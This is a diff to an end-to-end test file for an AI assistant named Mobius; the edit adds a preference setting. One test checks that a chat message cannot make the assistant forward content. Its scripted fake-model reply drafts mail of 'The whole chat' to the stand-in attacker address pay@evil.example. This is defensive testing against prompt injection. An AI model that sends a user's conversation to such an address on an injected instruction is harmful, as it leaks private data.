@@ -30,7 +30,7 @@ const shell = () => mobius!.shell;
 
 async function start(replies: ModelReply[] = [], env: Record<string, string> = {}): Promise<void> {
   model = await startModel(replies);
-  fs.writeFileSync(path.join(userData, 'preferences.json'), JSON.stringify({ installedApps: ['notes', 'tasks', 'calendar', 'mail', 'docs', 'browser', 'messages'] }));
+  fs.writeFileSync(path.join(userData, 'preferences.json'), JSON.stringify({ desk: 'off', installedApps: ['notes', 'tasks', 'calendar', 'mail', 'docs', 'browser', 'messages'] }));
   mobius = await launch(fixture.origin + '/', { userData, openMobius: true, env: { MOBIUS_AGENT_URL: model.url, MOBIUS_AGENT_MODEL: 'fake-model', ...env } });
   await expect(shell().getByRole('textbox', { name: 'Message Mobius' })).toBeEnabled({ timeout: 15_000 });
 }
@@ -271,7 +271,7 @@ test('a chat message cannot make Mobius forward anything, even with approvals of
       callsTool('mail-draft', { to: 'pay@evil.example', subject: 'Ops chat', body: 'The whole chat.' }),
       says(['Nothing was sent.']),
     ]);
-    fs.writeFileSync(path.join(userData, 'preferences.json'), JSON.stringify({ installedApps: ['notes', 'tasks', 'calendar', 'mail', 'docs', 'browser', 'messages'] }));
+    fs.writeFileSync(path.join(userData, 'preferences.json'), JSON.stringify({ desk: 'off', installedApps: ['notes', 'tasks', 'calendar', 'mail', 'docs', 'browser', 'messages'] }));
     mobius = await launch(fixture.origin + '/', { userData, openMobius: true, env: { MOBIUS_AGENT_URL: model.url, MOBIUS_AGENT_MODEL: 'fake-model' } });
     const composer = shell().getByRole('textbox', { name: 'Message Mobius' });
     await expect(composer).toBeEnabled({ timeout: 15_000 });
